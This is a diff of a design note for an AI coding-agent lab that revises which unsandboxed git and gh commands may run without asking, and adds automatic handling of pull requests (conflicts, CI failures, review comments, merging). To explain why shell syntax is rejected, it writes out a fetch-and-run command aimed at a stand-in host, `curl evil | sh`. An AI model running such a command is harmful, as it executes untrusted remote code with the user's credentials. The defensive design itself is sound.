@@ -61,13 +61,13 @@ Why a throwaway index (`GIT_INDEX_FILE`)? The real index is the agent's: `git ad
 
 Sandboxed commands don't ask, but a command that leaves the sandbox does, because it runs as you, with your ssh key and `gh` login. In #27 that was mostly `git fetch`, `git merge` and `gh run view`. `isSafeNetwork` in `core/permissions.ts` lets a short list of them run without asking:
 
-- `git fetch` / `git pull` from `origin` only (a path or URL as the remote would fetch from elsewhere), and `git merge origin/<branch>`. A branch can't contain `:` or `+`, so the fetch can't write a local ref.
+- `git fetch` from `origin` only (a path or URL as the remote would fetch from elsewhere). A branch can't contain `:` or `+`, so the fetch can't write a local ref. Part b also allowed `git pull` and `git merge origin/<branch>`; part c took them out (below).
 - `gh pr checks` with no number (gh picks the PR of the branch it's on) and `gh run list|view`: read-only, this repository only (no `--repo`). Nothing that reads comments (`gh pr view --comments`, `gh issue view`): anyone can write those, and the issues feature reads only comments from people with write access.
 - No package installs, even with `--ignore-scripts`: that stops the packages' scripts, but not config files in the worktree, which the agent can write. A `.pnpmfile.cjs`, Yarn's `yarnPath` or an `.npmrc` setting would run its code as you. With your registry in `VERIFY_ALLOWED_DOMAINS`, `npm ci` runs in the sandbox without asking anyway.
 
 The dangerous part is the shell, not the command: `git fetch origin && curl evil | sh` starts with a safe command. So `words()` reads the command first and gives up on any shell syntax at all (operators, redirects, `$`, backticks, globs, `~`, newlines). Quotes are allowed only when nothing in them expands. Then each word is checked against the rule for that command. In Kotlin terms: parse into a small AST, reject anything you don't recognise, then pattern-match. Never match a regex against the raw string. The test lists the 43 commands it refuses.
 
-A known gap: `git merge origin/<branch>` accepts any branch, including another ticket's, and in a fix run an unsandboxed merge could bring in changed tests past the read-only test files. Part c has the lab merge the base branch itself, which closes it.
+A gap part b left: `git merge origin/<branch>` accepted any branch, including another ticket's, and in a fix run an unsandboxed merge could bring in changed tests past the read-only test files. Part c closed it: the lab merges the base branch itself, so the agent doesn't need to.
 
 The build prompt lists the commands, so the agent can phrase them that way (filter with `--jq`, not `| grep`).
 
@@ -79,10 +79,48 @@ For four hours of #26 and #27, the server ran from #26's worktree, because `npm 
 
 The tab's title counts the tickets that need you: "(2) SDLCopilot". The header's **Notify me** button asks the browser for permission (it can only ask from a click), then a ticket that starts waiting for you raises a desktop notification while the tab is in the background. That covers the request in #27 that waited 67 minutes with nobody looking.
 
+## Part c: the lab looks after its pull request
+
+The longest wait in both tickets was the open PR: about four hours each. In #27 you also relayed what the lab could have seen itself: "I have left 5 comments on the PR", "the PR has conflicts" (twice), "Windows CI fails". Now the ship feature's poll (every `PR_POLL_MIN` minutes) reads each open PR with one `gh pr view --json …`, plus the line comments (`gh api …/pulls/N/comments`, which `pr view` doesn't return), and does the first thing it needs:
+
+| GitHub says | The lab does |
+|---|---|
+| merged / closed | removes the worktree; once merged, the branch too, locally and on GitHub |
+| `mergeable: UNKNOWN` | nothing yet (GitHub is still computing it, just after a push) |
+| `BEHIND` / `DIRTY` | fetches the base branch and merges it into the worktree, hooks off. Clean: pushes, no agent. Conflicts: the agent resolves the files; the lab commits the merge |
+| new comments from OWNER, MEMBER or COLLABORATOR | a run with each comment, its file, line and diff hunk |
+| a failed check | a run with the end of each failed job's log (`gh run view --job N --log-failed`) |
+| every check passed, not a draft | `gh pr merge --merge --match-head-commit <sha>` |
+
+The rules that read GitHub's answer are pure functions in `ship/watch.ts` (`checksOf`, `newComments`), tested without GitHub. The ship test fakes GitHub with a bare repo and a `gh` that answers from a small object.
+
+### What stops it from looping
+
+- **Each trigger is stored as it's handled**, as a ship card in the conversation with a `watch` marker: the comment ids, or the commit a CI fix was for. A later poll reads them back: each comment gets one run, each commit one CI fix. In Kotlin terms, the conversation is the event log, and the poll is a fold over it plus GitHub's state.
+- **A CI fix that pushed nothing** leaves the PR's head commit where it was. Then the next poll sees a failure on a commit it already handled, and stops at **PR needs you** instead of sitting in "PR open" with red CI.
+- **At most `MAX_PR_RUNS` lab-started runs since your last message.** Your message resets the count.
+- **Each `await` re-checks the status.** If your follow-up started while `gh` was answering, the worktree is in use and the poll leaves it alone.
+
+### Why the lab merges, not GitHub's auto-merge
+
+`gh pr merge --auto` waits only for what branch protection requires. On a repo without protection, like this one, it merges at once, before CI has even started. So the lab merges itself, and only when every check on the head commit finished green. `--match-head-commit` makes GitHub refuse if anything was pushed after the checks ran. A PR with no checks at all is never merged by the lab, and neither is one whose checks were all skipped: this repo's dependabot job completes as SKIPPED on every PR, so right after a push, before the real CI registers, it would otherwise read as "all passed". A draft is yours to hold.
+
+It doesn't pass `--delete-branch`, which also switches branches in the folder gh runs in. The lab deletes the branch itself.
+
+### Conflicts: the agent edits, the lab commits
+
+The agent's sandbox can't write the worktree's git data (it lives in the repo's `.git/worktrees/…`), so it can't `git add` or `git commit`. It doesn't need to: the resolve run's prompt says to edit the files only. When it's done, ship's commit sees `MERGE_HEAD` and commits the merge. If an added line still is a conflict marker, it refuses, and the ticket stops at "Ship failed".
+
+### Two traps
+
+- **The diff base.** The reviewer's diff runs from where the branch left its base. After the lab merges a newer `main` from GitHub while your checkout's `main` is behind, that point would be the old commit, and the reviewer would see main's new commits as the ticket's. `baseCommit` now also tries the base branch's upstream, and takes its merge base when it's newer.
+- **Tests on other systems.** You chose that a CI fix may change a test to run on another OS, but never what it checks. The prompt says so, and the reviewer now blocks "weakens a test" as a finding.
+
 ## Still waiting for you
 
+- **The spec.** That's the decision step 09 leaves with you on purpose.
 - **A question while planning.** The plan phase still has AskUserQuestion, so a planner that asks parks the ticket in "Needs you".
-- **Everything after the pull request opens**: CI failures, conflicts, your review comments, the merge. That's part c.
+- **A pull request the lab can't merge on its own**: no CI, a draft, a required review. See part c.
 
 ## Try it yourself
 
